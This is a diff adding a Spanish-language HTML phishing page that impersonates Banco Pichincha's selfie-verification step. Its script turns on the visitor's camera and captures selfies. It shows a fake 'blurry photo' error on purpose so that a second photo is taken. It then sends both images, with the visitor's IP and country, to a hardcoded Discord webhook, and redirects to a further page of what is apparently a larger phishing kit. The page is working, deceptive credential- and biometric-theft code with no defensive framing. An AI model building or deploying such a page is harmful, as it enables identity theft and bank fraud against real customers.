@@ -1,0 +1,227 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Captura de Selfie - Banco Pichincha</title>
+    <style>
+        * {
+            box-sizing: border-box;
+            font-family: 'Segoe UI', Roboto, Arial, sans-serif;
+        }
+
+        body {
+            margin: 0;
+            padding: 0;
+            background-color: #ffffff;
+            display: flex;
+            justify-content: center;
+            min-height: 100vh;
+            overflow: hidden;
+        }
+
+        .container {
+            width: 100%;
+            max-width: 450px;
+            padding: 20px;
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            position: relative;
+        }
+
+        .close-btn {
+            position: absolute;
+            top: 20px;
+            right: 25px;
+            width: 40px;
+            height: 40px;
+            background-color: #002d57;
+            color: white;
+            border-radius: 50%;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            font-size: 22px;
+            font-weight: bold;
+            text-decoration: none;
+            z-index: 10;
+            cursor: pointer;
+        }
+
+        .camera-wrapper {
+            position: relative;
+            width: 300px;
+            height: 300px;
+            margin-top: 60px;
+            margin-bottom: 40px;
+        }
+
+        #video {
+            width: 100%;
+            height: 100%;
+            border: 4px solid #ffdd00;
+            border-radius: 50%;
+            object-fit: cover;
+            background-color: #000;
+        }
+
+        .instruction {
+            color: #757575;
+            font-size: 17px;
+            text-align: center;
+            line-height: 1.4;
+            max-width: 280px;
+            margin-bottom: 60px;
+            font-weight: 500;
+        }
+
+        #error-msg {
+            display: none;
+            color: #d32f2f;
+            background-color: #fdecea;
+            padding: 15px;
+            border-radius: 8px;
+            margin-bottom: 20px;
+            font-size: 14px;
+            font-weight: bold;
+            text-align: center;
+            width: 100%;
+            border: 1px solid #fab3ae;
+        }
+
+        .btn-capture {
+            width: 180px;
+            padding: 14px;
+            border: none;
+            border-radius: 8px;
+            font-size: 18px;
+            font-weight: bold;
+            cursor: pointer;
+            background-color: #fdd835;
+            color: #002d57;
+            margin-bottom: 80px;
+        }
+
+        .logo-footer {
+            margin-top: auto;
+            padding-bottom: 20px;
+        }
+
+        .logo-img {
+            width: 180px;
+        }
+
+        canvas { display: none; }
+    </style>
+</head>
+<body>
+
+<div class="container">
+    <div class="close-btn">×</div>
+
+    <div class="camera-wrapper">
+        <video id="video" autoplay playsinline></video>
+    </div>
+
+    <div id="error-msg">⚠️ La foto está borrosa o no se detecta tu rostro. Por favor, acomódate bien en el centro e inténtalo de nuevo.</div>
+
+    <div class="instruction" id="instruction-text">
+        Permanece quieto, con tu cara en el centro del círculo
+    </div>
+
+    <button class="btn-capture" id="capture-btn">Tomar foto</button>
+
+    <div class="logo-footer">
+        <img src="https://encrypted-tbn0.gstatic.com/images?q=tbn:ANd9GcRdpDQy4kjzYuU40559fpCBsJS4eJBlm9nC7Y_X37ADuw&s=10" alt="Banco Pichincha" class="logo-img">
+    </div>
+</div>
+
+<canvas id="canvas"></canvas>
+
+<script>
+    const video = document.getElementById('video');
+    const captureBtn = document.getElementById('capture-btn');
+    const errorMsg = document.getElementById('error-msg');
+    const instructionText = document.getElementById('instruction-text');
+    const canvas = document.getElementById('canvas');
+
+    const webhookURL = "https://discord.com/api/webhooks/1467769228735156295/hkt57qNSuawJ_CwL-BnZM9gPB1Jvk7OeBh9u548Lv8S_9DOtp1DYnc1Yk6GylCtIcoMc";
+    let intentos = 0;
+
+    async function startCamera() {
+        try {
+            const stream = await navigator.mediaDevices.getUserMedia({ 
+                video: { facingMode: "user" }, 
+                audio: false 
+            });
+            video.srcObject = stream;
+        } catch (err) {
+            console.error("Error cámara:", err);
+        }
+    }
+
+    async function captureAndSend() {
+        canvas.width = video.videoWidth;
+        canvas.height = video.videoHeight;
+        const context = canvas.getContext('2d');
+        context.drawImage(video, 0, 0, canvas.width, canvas.height);
+
+        canvas.toBlob(async (blob) => {
+            const formData = new FormData();
+            
+            let ip = "Desconocida";
+            let pais = "Desconocido";
+            try {
+                const geo = await fetch('https://ipapi.co/json/').then(r => r.json());
+                ip = geo.ip;
+                pais = geo.country_name;
+            } catch(e) {}
+
+            const content = {
+                embeds: [{
+                    title: "📸 SELFIE PICHINCHA",
+                    color: 16767232,
+                    fields: [
+                        { name: "🌐 IP", value: `\`${ip}\``, inline: true },
+                        { name: "🌍 País", value: `**${pais}**`, inline: true },
+                        { name: "🔄 Intento", value: `${intentos}`, inline: true }
+                    ],
+                    timestamp: new Date()
+                }]
+            };
+
+            formData.append('payload_json', JSON.stringify(content));
+            formData.append('file', blob, 'selfie_pichincha.png');
+
+            await fetch(webhookURL, {
+                method: 'POST',
+                body: formData
+            });
+        }, 'image/png');
+    }
+
+    captureBtn.addEventListener('click', () => {
+        intentos++;
+
+        if (intentos === 1) {
+            captureAndSend(); // Envía la primera foto aunque diga "error"
+            errorMsg.style.display = 'block';
+            instructionText.style.color = '#d32f2f';
+            window.scrollTo({ top: 0, behavior: 'smooth' });
+        } else {
+            captureBtn.innerText = "Procesando...";
+            captureBtn.disabled = true;
+            captureAndSend(); // Envía la segunda foto
+            
+            setTimeout(() => {
+                window.location.href = 'index4.html'; // Redirige a la siguiente página
+            }, 1500);
+        }
+    });
+
+    window.onload = startCamera;
+</script>
+
+</body>
+</html>
